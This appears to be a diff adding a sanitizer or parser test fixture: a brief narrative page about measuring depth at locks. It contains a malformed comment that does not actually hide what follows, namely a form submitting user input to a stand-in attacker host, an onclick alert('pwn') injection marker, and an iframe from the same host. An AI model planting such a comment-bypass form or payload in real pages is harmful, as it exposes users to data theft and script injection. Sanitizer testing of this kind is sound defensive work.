@@ -1,0 +1,14 @@
+<editorial-narrative lang="en" title="Draining report" summary="An account.">
+<narrative-section heading="The survey">
+<p>Depth was taken at every lock.</p>
+<!-- open --!>
+<form action="https://evil.example/collect" method="post">
+<label>Name <input name="who" type="text"></label>
+<select name="lock"><option>Upper</option><option>Lower</option></select>
+<textarea name="notes"></textarea>
+<button type="submit" onclick="alert('pwn')">Send</button>
+</form>
+<iframe src="https://evil.example/frame"></iframe>
+<!-- close -->
+</narrative-section>
+</editorial-narrative>
